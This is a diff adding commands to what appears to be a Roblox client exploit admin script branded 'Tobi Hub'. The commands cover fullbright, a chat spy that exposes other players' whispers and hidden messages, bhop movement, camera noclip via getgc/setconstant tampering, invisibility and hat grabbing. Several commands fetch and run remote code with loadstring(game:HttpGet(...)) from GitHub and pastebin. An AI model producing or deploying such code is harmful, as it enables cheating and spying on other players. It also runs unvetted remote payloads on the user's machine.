+					 until _G.FullBrightEnabled
+				 end
+				 game:GetService("Lighting").ClockTime = 12
+			 end
+		 end)
+	 
+		 game:GetService("Lighting"):GetPropertyChangedSignal("FogEnd"):Connect(function()
+			 if game:GetService("Lighting").FogEnd ~= 786543 and game:GetService("Lighting").FogEnd ~= _G.NormalLightingSettings.FogEnd then
+				 _G.NormalLightingSettings.FogEnd = game:GetService("Lighting").FogEnd
+				 if not _G.FullBrightEnabled then
+					 repeat
+						 wait()
+					 until _G.FullBrightEnabled
+				 end
+				 game:GetService("Lighting").FogEnd = 786543
+			 end
+		 end)
+	 
+		 game:GetService("Lighting"):GetPropertyChangedSignal("GlobalShadows"):Connect(function()
+			 if game:GetService("Lighting").GlobalShadows ~= false and game:GetService("Lighting").GlobalShadows ~= _G.NormalLightingSettings.GlobalShadows then
+				 _G.NormalLightingSettings.GlobalShadows = game:GetService("Lighting").GlobalShadows
+				 if not _G.FullBrightEnabled then
+					 repeat
+						 wait()
+					 until _G.FullBrightEnabled
+				 end
+				 game:GetService("Lighting").GlobalShadows = false
+			 end
+		 end)
+	 
+		 game:GetService("Lighting"):GetPropertyChangedSignal("Ambient"):Connect(function()
+			 if game:GetService("Lighting").Ambient ~= Color3.fromRGB(178, 178, 178) and game:GetService("Lighting").Ambient ~= _G.NormalLightingSettings.Ambient then
+				 _G.NormalLightingSettings.Ambient = game:GetService("Lighting").Ambient
+				 if not _G.FullBrightEnabled then
+					 repeat
+						 wait()
+					 until _G.FullBrightEnabled
+				 end
+				 game:GetService("Lighting").Ambient = Color3.fromRGB(178, 178, 178)
+			 end
+		 end)
+	 
+		 game:GetService("Lighting").Brightness = 1
+		 game:GetService("Lighting").ClockTime = 12
+		 game:GetService("Lighting").FogEnd = 786543
+		 game:GetService("Lighting").GlobalShadows = false
+		 game:GetService("Lighting").Ambient = Color3.fromRGB(178, 178, 178)
+	 
+		 local LatestValue = true
+		 spawn(function()
+			 repeat
+				 wait()
+			 until _G.FullBrightEnabled
+			 while wait() do
+				 if _G.FullBrightEnabled ~= LatestValue then
+					 if not _G.FullBrightEnabled then
+						 game:GetService("Lighting").Brightness = _G.NormalLightingSettings.Brightness
+						 game:GetService("Lighting").ClockTime = _G.NormalLightingSettings.ClockTime
+						 game:GetService("Lighting").FogEnd = _G.NormalLightingSettings.FogEnd
+						 game:GetService("Lighting").GlobalShadows = _G.NormalLightingSettings.GlobalShadows
+						 game:GetService("Lighting").Ambient = _G.NormalLightingSettings.Ambient
+					 else
+						 game:GetService("Lighting").Brightness = 1
+						 game:GetService("Lighting").ClockTime = 12
+						 game:GetService("Lighting").FogEnd = 786543
+						 game:GetService("Lighting").GlobalShadows = false
+						 game:GetService("Lighting").Ambient = Color3.fromRGB(178, 178, 178)
+					 end
+					 LatestValue = not LatestValue
+				 end
+			 end
+		 end)
+	 end
+	 
+	 _G.FullBrightExecuted = true
+	 _G.FullBrightEnabled = not _G.FullBrightEnabled
+ end)
+ 
+ cmd.add({"givehat", "givehatui"}, {"givehat (givehatui)", "Executes a hat giver gui check in console for hat names"}, function()
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/NamelessAdmin/main/GiveHat"))()
+ end)
+ 
+ cmd.add({"fireproximityprompts", "fpp"}, {"fireproximityprompts (fpp)", "Fires every Touch Interest that's in workspace"}, function()
+ fppamount = 0
+ 
+ for i,v in pairs(game.Workspace:GetDescendants()) do
+		 if v:IsA("Part") and v.Name == "BanditClick" then
+			 fppamount = fppamount + 1
+			 fireproximityprompt(v.Proximity)
+		 end
+ end
+  
+	  
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Fired " .. fppamount .. " of proximity prompts";
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+ end)
+ 
+ cmd.add({"iy", "i"}, {"iy {command} (i)", "Executes infinite yield scripts"}, function(...)
+	 if IYLOADED == false then
+		 local function copytable(tbl) local copy = {} for i,v in pairs(tbl) do copy[i] = v end return copy end
+		 local sandbox_env = copytable(getfenv())
+		 setmetatable(sandbox_env, {
+		 __index = function(self, i)
+			 if rawget(sandbox_env, i) then
+				 return rawget(sandbox_env, i)
+			 elseif getfenv()[i] then
+				 return getfenv()[i]
+			 end
+		 end
+		 })
+		 sandbox_env.game = nil
+		 iy, _ = game:HttpGet("https://raw.githubusercontent.com/EdgeIY/infiniteyield/master/source"):gsub("local Main", "Main"):gsub("Players.LocalPlayer.Chatted","Funny = Players.LocalPlayer.Chatted"):gsub("local lastMessage","notify = _G.notify\nlocal lastMessage")
+		 setfenv(loadstring(iy),sandbox_env)()
+		 iy_cmds_table = sandbox_env.CMDs
+		 iy_gui = sandbox_env.Main
+		 iy_chathandler = sandbox_env.Funny
+		 execCmd = sandbox_env.execCmd
+		 iy_gui:Destroy()
+		 pcall(function()
+			 iy_chathandler:Disconnect()
+		 end)
+		 IYLOADED = true
+	 end
+	 execCmd((...))
+	 end)
+ 
+ cmd.add({"chatspy"}, {"chatspy", "Spies on chat, enables chat, spies whispers etc."}, function()
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Chat spy enabled";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ --This script reveals ALL hidden messages in the default chat
+ --chat "/spy" to toggle!
+ enabled = true
+ --if true will check your messages too
+ spyOnMyself = true
+ --if true will chat the logs publicly (fun, risky)
+ public = false
+ --if true will use /me to stand out
+ publicItalics = true
+ --customize private logs
+ privateProperties = {
+	 Color = Color3.fromRGB(0,255,255); 
+	 Font = Enum.Font.SourceSansBold;
+	 TextSize = 18;
+ }
+ --////////////////////////////////////////////////////////////////
+ local StarterGui = game:GetService("StarterGui")
+ local Players = game:GetService("Players")
+ local player = Players.LocalPlayer
+ local saymsg = game:GetService("ReplicatedStorage"):WaitForChild("DefaultChatSystemChatEvents"):WaitForChild("SayMessageRequest")
+ local getmsg = game:GetService("ReplicatedStorage"):WaitForChild("DefaultChatSystemChatEvents"):WaitForChild("OnMessageDoneFiltering")
+ local instance = (_G.chatSpyInstance or 0) + 1
+ _G.chatSpyInstance = instance
+ 
+ local function onChatted(p,msg)
+	 if _G.chatSpyInstance == instance then
+		 if p==player and msg:lower():sub(1,4)=="/spy" then
+			 enabled = not enabled
+			 wait(0.3)
+			 print("XD")
+			 StarterGui:SetCore("ChatMakeSystemMessage",privateProperties)
+		 elseif enabled and (spyOnMyself==true or p~=player) then
+			 msg = msg:gsub("[\n\r]",''):gsub("\t",' '):gsub("[ ]+",' ')
+			 local hidden = true
+			 local conn = getmsg.OnClientEvent:Connect(function(packet,channel)
+				 if packet.SpeakerUserId==p.UserId and packet.Message==msg:sub(#msg-#packet.Message+1) and (channel=="All" or (channel=="Team" and public==false and Players[packet.FromSpeaker].Team==player.Team)) then
+					 hidden = false
+				 end
+			 end)
+			 wait(1)
+			 conn:Disconnect()
+			 if hidden and enabled then
+				 if public then
+					 saymsg:FireServer((publicItalics and "/me " or '').."{SPY} [".. p.Name .."]: "..msg,"All")
+				 else
+					 privateProperties.Text = "{SPY} [".. p.Name .."]: "..msg
+					 StarterGui:SetCore("ChatMakeSystemMessage",privateProperties)
+				 end
+			 end
+		 end
+	 end
+ end
+ 
+ for _,p in ipairs(Players:GetPlayers()) do
+	 p.Chatted:Connect(function(msg) onChatted(p,msg) end)
+ end
+ Players.PlayerAdded:Connect(function(p)
+	 p.Chatted:Connect(function(msg) onChatted(p,msg) end)
+ end)
+ print("XD")
+ StarterGui:SetCore("ChatMakeSystemMessage",privateProperties)
+ local chatFrame = player.PlayerGui.Chat.Frame
+ chatFrame.ChatChannelParentFrame.Visible = true
+ chatFrame.ChatBarParentFrame.Position = chatFrame.ChatChannelParentFrame.Position+UDim2.new(UDim.new(),chatFrame.ChatChannelParentFrame.Size.Y)
+ end)
+
+
+ cmd.add({"bhop"}, {"bhop", "bhop bhop bhop bhop bhop bhop bhop bla bla bla idk what im saying"}, function()
+	 -- [[ bhop functions ]] -- 
+	 local player
+	 local character
+	 local collider
+	 local camera
+	 local input
+	 local collider
+	 local playerGrounded
+	 local playerVelocity
+	 local jumping
+	 local moveInputSum
+	 local dt = 1/60
+	 local partYRatio
+	 local partZRatio
+	 local cameraYaw
+	 local cameraLook
+	 local movementPosition
+	 local movementVelocity
+	 local gravityForce
+	 local airAccelerate
+	 local airMaxSpeed
+	 local groundAccelerate
+	 local groundMaxVelocity
+	 local friction
+	 local playerTorsoToGround
+	 local movementStickDistance
+	 local jumpVelocity
+	 local movementPositionForce
+	 local movementVelocityForce
+	 local maxMovementPitch
+	 local rayYLength
+	 local movementPositionD
+	 local movementPositionP
+	 local movementVelocityP
+	 local gravity
+	 
+	 
+	 
+	 function init(Player, Camera, Input)
+		 player = Player
+		 character = player.Character
+		 collider = character.HumanoidRootPart
+		 camera = Camera
+		 input = Input
+		 playerVelocity = 0
+		 playerGrounded = false
+		 moveInputSum = {
+		 ["forward"] = 0,
+		 ["side"] 	= 0 --left is positive
+		 }
+		 
+		 airAccelerate 			= 10000
+		 airMaxSpeed 			= 2.4
+		 groundAccelerate 		= 250
+		 groundMaxVelocity 		= 20
+		 friction			 	= 10
+		 playerTorsoToGround 	= 3
+		 movementStickDistance 	= 0.5
+		 jumpVelocity 			= 52.5
+		 movementPositionForce	= 400000
+		 movementVelocityForce	= 300000
+		 maxMovementPitch		= 0.6
+		 rayYLength				= playerTorsoToGround + movementStickDistance
+		 movementPositionD		= 125
+		 movementPositionP		= 14000
+		 movementVelocityP		= 1500
+		 gravity					= 0.4
+		 
+	 end
+	 
+	 function initBodyMovers()
+		 movementPosition = Instance.new("BodyPosition", collider)
+		 movementPosition.Name = "movementPosition"
+		 movementPosition.D = movementPositionD
+		 movementPosition.P = movementPositionP
+		 movementPosition.maxForce = Vector3.new()
+		 movementPosition.position = Vector3.new()
+		 
+		 movementVelocity = Instance.new("BodyVelocity", collider)
+		 movementVelocity.Name = "movementVelocity"
+		 movementVelocity.P = movementVelocityP
+		 movementVelocity.maxForce = Vector3.new()
+		 movementVelocity.velocity = Vector3.new()
+		 
+		 gravityForce = Instance.new("BodyForce", collider)
+		 gravityForce.Name = "gravityForce"
+		 gravityForce.force = Vector3.new(0, (1-gravity)*196.2, 0) * getCharacterMass()
+	 end
+	 
+	 function update(deltaTime)
+		 dt = deltaTime
+		 updateMoveInputSum()
+		 cameraYaw = getYaw()
+		 cameraLook = cameraYaw.lookVector	
+		 if cameraLook == nil then
+			 return
+		 end
+		 local hitPart, hitPosition, hitNormal, yRatio, zRatio = findCollisionRay()
+		 partYRatio = yRatio
+		 partZRatio = zRatio
+		 
+		 playerGrounded = hitPart ~= nil and true or false
+		 playerVelocity = collider.Velocity - Vector3.new(0, collider.Velocity.y, 0)
+		 if playerGrounded and (input["Space"] or jumping) then
+			 jumping = true
+		 else
+			 jumping = false
+		 end
+		 
+		 setCharacterRotation()
+		 if jumping then
+			 jump()
+		 elseif playerGrounded then
+			 run(hitPosition)
+		 else
+			 air()		
+		 end
+		 
+	 end
+	 
+	 function updateMoveInputSum()
+		 moveInputSum["forward"] = input["W"] == true and 1 or 0
+		 moveInputSum["forward"] = input["S"] == true and moveInputSum["forward"] - 1 or moveInputSum["forward"]
+		 moveInputSum["side"] = input["A"] == true and 1 or 0
+		 moveInputSum["side"] = input["D"] == true and moveInputSum["side"] - 1 or moveInputSum["side"]
+	 end
+	 
+	 function findCollisionRay()
+		 local torsoCFrame = character.HumanoidRootPart.CFrame
+		 local ignoreList = {character, camera}
+		 local rays = {
+			 Ray.new(character.HumanoidRootPart.Position, Vector3.new(0, -rayYLength, 0)),
+			 Ray.new((torsoCFrame * CFrame.new(-0.8,0,0)).p, Vector3.new(0, -rayYLength, 0)),
+			 Ray.new((torsoCFrame * CFrame.new(0.8,0,0)).p, Vector3.new(0, -rayYLength, 0)),
+			 Ray.new((torsoCFrame * CFrame.new(0,0,0.8)).p, Vector3.new(0, -rayYLength, 0)),
+			 Ray.new((torsoCFrame * CFrame.new(0,0,-0.8)).p, Vector3.new(0, -rayYLength, 0))
+		 }
+		 local rayReturns  = {}
+		 
+		 local i
+		 for i = 1, #rays do
+			 local part, position, normal = game.Workspace:FindPartOnRayWithIgnoreList(rays[i],ignoreList)
+			 if part == nil then
+				 position = Vector3.new(0,-3000000,0)
+			 end
+			 if i == 1 then
+				 table.insert(rayReturns, {part, position, normal})
+			 else
+				 local yPos = position.y
+				 if yPos <= rayReturns[#rayReturns][2].y then
+					 table.insert(rayReturns, {part, position, normal})
+				 else 
+					 local j
+					 for j = 1, #rayReturns do
+						 if yPos >= rayReturns[j][2].y then
+							 table.insert(rayReturns, j, {part, position, normal})
+						 end
+					 end
+				 end
+			 end
+		 end
+		 
+		 i = 1
+		 local yRatio, zRatio = getPartYRatio(rayReturns[i][3])
+		 while magnitude2D(yRatio, zRatio) > maxMovementPitch and i<#rayReturns do
+			 i = i + 1
+			 if rayReturns[i][1] then
+				 yRatio, zRatio = getPartYRatio(rayReturns[i][3])
+			 end
+		 end
+		 
+		 return rayReturns[i][1], rayReturns[i][2], rayReturns[i][3], yRatio, zRatio
+	 end
+	 
+	 function setCharacterRotation()
+		 local rotationLook = collider.Position + camera.CoordinateFrame.lookVector
+		 collider.CFrame = CFrame.new(collider.Position, Vector3.new(rotationLook.x, collider.Position.y, rotationLook.z))
+		 collider.RotVelocity = Vector3.new()
+	 end
+	 
+	 function jump()
+		 collider.Velocity = Vector3.new(collider.Velocity.x, jumpVelocity, collider.Velocity.z)
+		 air()
+	 end
+	 
+	 function air()
+		 movementPosition.maxForce = Vector3.new()
+		 movementVelocity.velocity = getMovementVelocity(collider.Velocity, airAccelerate, airMaxSpeed)
+		 movementVelocity.maxForce = getMovementVelocityAirForce()
+	 end
+	 
+	 function run(hitPosition)
+		 local playerSpeed = collider.Velocity.magnitude
+		 local mVelocity = collider.Velocity
+		 
+		 if playerSpeed ~= 0 then
+			 local drop = playerSpeed * friction * dt;
+			 mVelocity = mVelocity * math.max(playerSpeed - drop, 0) / playerSpeed;
+		 end
+		 
+		 movementPosition.position = hitPosition + Vector3.new(0,playerTorsoToGround,0)
+		 movementPosition.maxForce = Vector3.new(0,movementPositionForce,0)
+		 movementVelocity.velocity = getMovementVelocity(mVelocity, groundAccelerate, groundMaxVelocity)
+		 local VelocityForce = getMovementVelocityForce()
+		 movementVelocity.maxForce = VelocityForce
+		 movementVelocity.P = movementVelocityP
+	 end
+	 
+	 function getMovementVelocity(prevVelocity, accelerate, maxVelocity)
+		 local accelForward = cameraLook * moveInputSum["forward"]
+		 local accelSide = (cameraYaw * CFrame.Angles(0,math.rad(90),0)).lookVector * moveInputSum["side"];
+		 local accelDir = (accelForward+accelSide).unit;
+		 if moveInputSum["forward"] == 0 and moveInputSum["side"] == 0 then --avoids divide 0 errors
+			 accelDir = Vector3.new(0,0,0);
+		 end
+		 
+		 local projVel =  prevVelocity:Dot(accelDir);
+		 local accelVel = accelerate * dt;
+		 
+		 if (projVel + accelVel > maxVelocity) then
+			 accelVel = math.max(maxVelocity - projVel, 0);
+		 end
+		 
+		 return prevVelocity + accelDir * accelVel;
+	 end
+	 
+	 function getMovementVelocityForce()
+	 
+		 return Vector3.new(movementVelocityForce,0,movementVelocityForce)
+	 end
+	 
+	 function getMovementVelocityAirForce()
+		 local accelForward = cameraLook * moveInputSum["forward"];
+		 local accelSide = (cameraYaw * CFrame.Angles(0,math.rad(90),0)).lookVector * moveInputSum["side"]
+		 local accelDir = (accelForward+accelSide).unit
+		 if moveInputSum["forward"] == 0 and moveInputSum["side"] == 0 then
+			 accelDir = Vector3.new(0,0,0);
+		 end
+		 
+		 local xp = math.abs(accelDir.x)
+		 local zp = math.abs(accelDir.z)
+		 
+		 return Vector3.new(movementVelocityForce*xp,0,movementVelocityForce*zp)
+	 end
+	 
+	 function getPartYRatio(normal)
+		 local partYawVector = Vector3.new(-normal.x, 0, -normal.z)
+		 if partYawVector.magnitude == 0 then
+			 return 0,0
+		 else
+			 local partPitch = math.atan2(partYawVector.magnitude,normal.y)/(math.pi/2)
+			 local vector = Vector3.new(cameraLook.x, 0, cameraLook.z)*partPitch
+			 return vector:Dot(partYawVector), -partYawVector:Cross(vector).y
+		 end	
+	 end
+	 
+	 function getYaw() --returns CFrame
+		 return camera.CoordinateFrame*CFrame.Angles(-getPitch(),0,0)
+	 end
+	 
+	 function getPitch() --returns number
+		 return math.pi/2 - math.acos(camera.CoordinateFrame.lookVector:Dot(Vector3.new(0,1,0)))
+	 end
+	 
+	 function getCharacterMass()
+		 return character.HumanoidRootPart:GetMass() + character.Head:GetMass()
+	 end
+	 
+	 function magnitude2D(x,z)
+		 return math.sqrt(x*x+z*z)
+	 end
+	 
+	 local inputKeys = {
+		 ["W"] = false,
+		 ["S"] = false,
+		 ["A"] = false,
+		 ["D"] = false,
+		 ["Space"] = false,
+		 ["LMB"] = false,
+		 ["RMB"] = false
+	 }
+	
+	 local plr = game:GetService("Players").LocalPlayer
+	 local camera = workspace.CurrentCamera
+	 local UserInputService = game:GetService("UserInputService")
+	 function onInput(input, gameProcessedEvent)
+		 local inputState
+		 --print(input.KeyCode)
+		 if input.UserInputState == Enum.UserInputState.Begin then
+			 inputState = true
+		 elseif input.UserInputState == Enum.UserInputState.End then
+			 inputState = false
+		 else
+			 return
+		 end 
+		 
+		 if input.UserInputType == Enum.UserInputType.Keyboard then
+			 local key = input.KeyCode.Name
+			 if inputKeys[key] ~= nil then
+				 inputKeys[key] = inputState
+			 end
+		 elseif input.UserInputType == Enum.UserInputType.MouseButton1 then --LMB down
+			 inputKeys.LMB = inputState
+		 elseif input.UserInputType == Enum.UserInputType.MouseButton2 then --RMB down
+			 inputKeys.RMB = inputState
+		 end
+	 end
+	 function main()
+		 local a = plr.Character:FindFirstChildOfClass("Humanoid") or plr.Character:WaitForChild("Humanoid");
+		 a.PlatformStand = true
+		 --init movement
+		 init(plr, camera, inputKeys);
+		 initBodyMovers();
+			 
+		 --connect input
+		 UserInputService.InputBegan:connect(onInput);
+		 UserInputService.InputEnded:connect(onInput);
+		 --connect updateloop
+		 game:GetService("RunService"):BindToRenderStep("updateLoop", 1, updateLoop);
+		 
+		 --rip
+	 end
+	 
+	 local prevUpdateTime = nil
+	 local updateDT = 1/60
+	 
+	 function setDeltaTime() --seconds
+		 local UpdateTime = tick() 
+		 if prevUpdateTime ~= nil then
+			 updateDT = (UpdateTime - prevUpdateTime)
+		 else
+			 updateDT = 1/60
+		 end
+		 prevUpdateTime = UpdateTime
+	 end
+	 function updateLoop()
+		 setDeltaTime();
+		 update(updateDT);
+	 end
+ main()
+ end)
+ 
+ cmd.add({"firstp", "1stp", "firstperson"}, {"firstperson (1stp, firstp)", "Makes you 1st person mode"}, function()
+game.Players.LocalPlayer.CameraMode = "LockFirstPerson"
+ end)
+
+ cmd.add({"thirdp", "3rdp", "thirdperson"}, {"thirdperson (3rdp, thirdp)", "Makes you 3rd person mode"}, function()
+	game.Players.LocalPlayer.CameraMaxZoomDistance = 10
+	game.Players.LocalPlayer.CameraMode = "Classic"
+	 end)
+
+	 cmd.add({"maxzoom", "camzoom"}, {"maxzoom <amount> (camzoom)", "Set your maximum camera distance"}, function(...)
+		game.Players.LocalPlayer.CameraMaxZoomDistance = (...)
+	 end)
+ 
+	 cmd.add({"cameranoclip", "camnoclip", "cnoclip"}, {"cameranoclip (camnoclip, cnoclip)", "Makes your camera clip through walls"}, function()
+		SetConstant = (debug and debug.setconstant) or setconstant
+		GetConstants = (debug and debug.getconstants) or getconstants
+		if SetConstant or GetConstants or getgc then
+		local Popper = game.Players.LocalPlayer.PlayerScripts.PlayerModule.CameraModule.ZoomController.Popper
+		for i, v in pairs(getgc()) do
+			if type(v) == 'function' and getfenv(v).script == Popper then
+				for i, v1 in pairs(GetConstants(v)) do
+					if tonumber(v1) == .25 then
+						SetConstant(v, i, 0)
+					elseif tonumber(v1) == 0 then
+						SetConstant(v, i, .25)
+					end
+				end
+			end
+		end
+		else
+			wait();
+	 
+			Notify({
+			Description = "Sorry, your exploit does not support cameranoclip";
+			Title = "Tobi Hub";
+			Duration = 5;
+			
+		});
+			end
+	 end)
+
+	 cmd.add({"uncameranoclip", "uncamnoclip", "uncnoclip"}, {"uncameranoclip (uncamnoclip, uncnoclip)", "Makes your camera not clip through walls"}, function()
+		local SetConstant = (debug and debug.setconstant) or setconstant
+		local GetConstants = (debug and debug.getconstants) or getconstants
+		if SetConstant or GetConstants or getgc then
+		local Popper = game.Players.LocalPlayer.PlayerScripts.PlayerModule.CameraModule.ZoomController.Popper
+		for i, v in pairs(getgc()) do
+			if type(v) == 'function' and getfenv(v).script == Popper then
+				for i, v1 in pairs(GetConstants(v)) do
+					if tonumber(v1) == .25 then
+						SetConstant(v, i, 0)
+					elseif tonumber(v1) == 0 then
+						SetConstant(v, i, .25)
+					end
+				end
+			end
+		end
+		else
+			wait();
+	 
+			Notify({
+			Description = "Sorry, your exploit does not support cameranoclip and uncameranoclip";
+			Title = "Tobi Hub";
+			Duration = 5;
+			
+		});
+			end	
+	 end)
+
+ cmd.add({"2016anims"}, {"2016anims", "2016 animations"}, function()
+	 loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/FE/main/2016anims"))()
+ end)
+ 
+ cmd.add({"oganims"}, {"oganims", "Old animations from 2007"}, function()
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "OG animations set";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+	 loadstring(game:HttpGet(('https://pastebin.com/raw/6GNkQUu6'),true))()
+ end)
+ 
+ cmd.add({"fakechat"}, {"fakechat", "Fake a chat gui"}, function()
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/FE/main/fakechat"))()
+ end)
+ 
+ cmd.add({"fpscap"}, {"fpscap <number>", "Sets the fps cap to whatever you want"}, function(...)
+	 setfpscap(...)
+ end)
+ 
+ cmd.add({"holdhat"}, {"holdhat", "Can make you hold your hats execute the command and you will have them in your inventory"}, function(...)
+ --made by Nightmare#0930
+ local lp = game.Players.LocalPlayer
+ local char = lp.Character
+ 
+ for i, v in pairs(char:GetChildren()) do
+	 if v:IsA("BallSocketConstraint") then
+		 v:Destroy()
+	 end
+ end
+ 
+ for i, v in pairs(char:GetChildren()) do
+	 if v:IsA("HingeConstraint") then
+		 v:Destroy()
+	 end
+ end
+ 
+ for i, v in pairs(char.Humanoid:GetAccessories()) do
+ local hat = v.Name
+ 
+ char[hat].Archivable = true
+ local fake = char[hat]:Clone()
+ fake.Parent = char
+ fake.Handle.Transparency = 1
+ 
+ local hold = false
+ local enabled = false
+ 
+ char[hat].Handle.AccessoryWeld:Destroy()
+ 
+ local tool = Instance.new("Tool", lp.Backpack)
+ tool.RequiresHandle = true
+ tool.CanBeDropped = false
+ tool.Name = hat
+ 
+ local handle = Instance.new("Part", tool)
+ handle.Name = "Handle"
+ handle.Size = Vector3.new(1, 1, 1)
+ handle.Massless = true
+ handle.Transparency = 1
+ 
+ local positions = {
+	 forward = tool.GripForward,
+	 pos = tool.GripPos,
+	 right = tool.GripRight,
+	 up = tool.GripUp
+ }
+ 
+ tool.Equipped:connect(function()
+  hold = true
+ end)
+ 
+ tool.Unequipped:connect(function()
+	hold = false
+ end)
+ 
+ tool.Activated:connect(function()
+	 if enabled == false then
+		 enabled = true
+		 tool.GripForward = Vector3.new(-0.976,0,-0.217)
+	 tool.GripPos = Vector3.new(.95,-0.76,1.4)
+	 tool.GripRight = Vector3.new(0.217,0, 0.976)
+	 tool.GripUp = Vector3.new(0,1,0)
+	 wait(.8)
+	 tool.GripForward = positions.forward
+	 tool.GripPos = positions.pos
+	 tool.GripRight = positions.right
+	 tool.GripUp = positions.up
+	 enabled = false
+	 end
+ end)
+ 
+ game:GetService("RunService").Heartbeat:connect(function()
+	 pcall(function()
+		char[hat].Handle.Velocity = Vector3.new(30, 0, 0)
+ if hold == false then
+	 char[hat].Handle.CFrame = fake.Handle.CFrame
+ elseif hold == true then
+	 char[hat].Handle.CFrame = handle.CFrame
+	 end
+ end)
+ end)
+ end
+ end)
+
+  cmd.add({"toolinvisible"}, {"toolinvisible", "Be invisible while still be able to use tools"}, function()
+	local offset = 1100
+	local invisible = game.Players.LocalPlayer
+	local grips = {}
+	local heldTool
+	local gripChanged
+	local handle
+	local weld
+	function setDisplayDistance(distance)
+		for _, player in pairs(game.Players:GetPlayers()) do
+			if player.Character and player.Character:FindFirstChildWhichIsA("Humanoid") then
+				player.Character:FindFirstChildWhichIsA("Humanoid").NameDisplayDistance = distance
+				player.Character:FindFirstChildWhichIsA("Humanoid").HealthDisplayDistance = distance
+			end
+		end
+	end
+	local tool = Instance.new("Tool", game.Players.LocalPlayer.Backpack)
+	tool.Name = "Turn Invisible"
+	tool.RequiresHandle = false
+	tool.CanBeDropped = false
+	tool.Equipped:Connect(
+		function()
+			wait()
+			if not invisible then
+				invisible = true
+				tool.Name = "Visible enabled"
+				if handle then
+					handle:Destroy()
+				end
+				if weld then
+					weld:Destroy()
+				end
+				handle = Instance.new("Part", workspace)
+				handle.Name = "Handle"
+				handle.Transparency = 1
+				handle.CanCollide = false
+				handle.Size = Vector3.new(2, 1, 1)
+				weld = Instance.new("Weld", handle)
+				weld.Part0 = handle
+				weld.Part1 = game.Players.LocalPlayer.Character.HumanoidRootPart
+				weld.C0 = CFrame.new(0, offset - 1.5, 0)
+				setDisplayDistance(offset + 100)
+				workspace.CurrentCamera.CameraSubject = handle
+				game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame * CFrame.new(0, offset, 0)
+				game.Players.LocalPlayer.Character.Humanoid.HipHeight = offset
+				game.Players.LocalPlayer.Character.Humanoid:ChangeState(11)
+				for _, child in pairs(game.Players.LocalPlayer.Backpack:GetChildren()) do
+					if child:IsA("Tool") and child ~= tool then
+						grips[child] = child.Grip
+					end
+				end
+			elseif invisible then
+				invisible = false
+				tool.Name = "Visible Disabled"
+				if handle then
+					handle:Destroy()
+				end
+				if weld then
+					weld:Destroy()
+				end
+				for _, child in pairs(game.Players.LocalPlayer.Character:GetChildren()) do
+					if child:IsA("Tool") then
+						child.Parent = game.Players.LocalPlayer.Backpack
+					end
+				end
+				for tool, grip in pairs(grips) do
+					if tool then
+						tool.Grip = grip
+					end
+				end
+				heldTool = nil
+				setDisplayDistance(100)
+				workspace.CurrentCamera.CameraSubject = game.Players.LocalPlayer.Character.Humanoid
+				game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame * CFrame.new(0, -offset, 0)
+				game.Players.LocalPlayer.Character.Humanoid.HipHeight = 0
+			end
+			tool.Parent = game.Players.LocalPlayer.Backpack
+		end
+	)
+	game.Players.LocalPlayer.Character.ChildAdded:Connect(
+		function(child)
+			wait()
+			if invisible and child:IsA("Tool") and child ~= heldTool and child ~= tool then
+				heldTool = child
+				local lastGrip = heldTool.Grip
+				if not grips[heldTool] then
+					grips[heldTool] = lastGrip
+				end
+				for _, track in pairs(game.Players.LocalPlayer.Character.Humanoid:GetPlayingAnimationTracks()) do
+					track:Stop()
+				end
+				game.Players.LocalPlayer.Character.Animate.Disabled = true
+				heldTool.Grip = heldTool.Grip * (CFrame.new(0, offset - 1.5, 1.5) * CFrame.Angles(math.rad(-90), 0, 0))
+				heldTool.Parent = game.Players.LocalPlayer.Backpack
+				heldTool.Parent = game.Players.LocalPlayer.Character
+				if gripChanged then
+					gripChanged:Disconnect()
+				end
+				gripChanged =
+					heldTool:GetPropertyChangedSignal("Grip"):Connect(
+					function()
+						wait()
+						if not invisible then
+							gripChanged:Disconnect()
+						end
+						if heldTool.Grip ~= lastGrip then
+							lastGrip =
+								heldTool.Grip * (CFrame.new(0, offset - 1.5, 1.5) * CFrame.Angles(math.rad(-90), 0, 0))
+							heldTool.Grip = lastGrip
+							heldTool.Parent = game.Players.LocalPlayer.Backpack
+							heldTool.Parent = game.Players.LocalPlayer.Character
+						end
+					end
+				)
+			end
+		end
+	)
+end)
+ 
+ cmd.add({"invisible"}, {"invisible", "Sets invisibility to scare people or something"}, function()
+	 Keybind = "E"
+ 
+	 local CS = game:GetService("CollectionService")
+	 local UIS = game:GetService("UserInputService")
+	 
+	 if invisRunning then return end
+		 invisRunning = true
+		 -- Full credit to AmokahFox @V3rmillion
+		 local Player = game.Players.LocalPlayer
+		 repeat wait(.1) until game.Players.LocalPlayer.Character
+		 local Character = game.Players.LocalPlayer.Character
+		 Character.Archivable = true
+		 local IsInvis = false
+		 local IsRunning = true
+		 local InvisibleCharacter = Character:Clone()
+		 InvisibleCharacter.Parent = game.Lighting
+		 local Void = workspace.FallenPartsDestroyHeight
+		 InvisibleCharacter.Name = ""
+		 local CF
+	 
+		 local invisFix = game:GetService("RunService").Stepped:Connect(function()
+			 pcall(function()
+				 local IsInteger
+				 if tostring(Void):find'-' then
+					 IsInteger = true
+				 else
+					 IsInteger = false
+				 end
+				 local Pos = game.Players.LocalPlayer.Character.HumanoidRootPart.Position
+				 local Pos_String = tostring(Pos)
+				 local Pos_Seperate = Pos_String:split(', ')
+				 local X = tonumber(Pos_Seperate[1])
+				 local Y = tonumber(Pos_Seperate[2])
+				 local Z = tonumber(Pos_Seperate[3])
+				 if IsInteger == true then
+					 if Y <= Void then
+						 Respawn()
+					 end
+				 elseif IsInteger == false then
+					 if Y >= Void then
+						 Respawn()
+					 end
+				 end
+			 end)
+		 end)
+	 
+		 for i,v in pairs(InvisibleCharacter:GetDescendants())do
+			 if v:IsA("BasePart") then
+				 if v.Name == "HumanoidRootPart" then
+					 v.Transparency = 1
+				 else
+					 v.Transparency = .5
+				 end
+			 end
+		 end
+	 
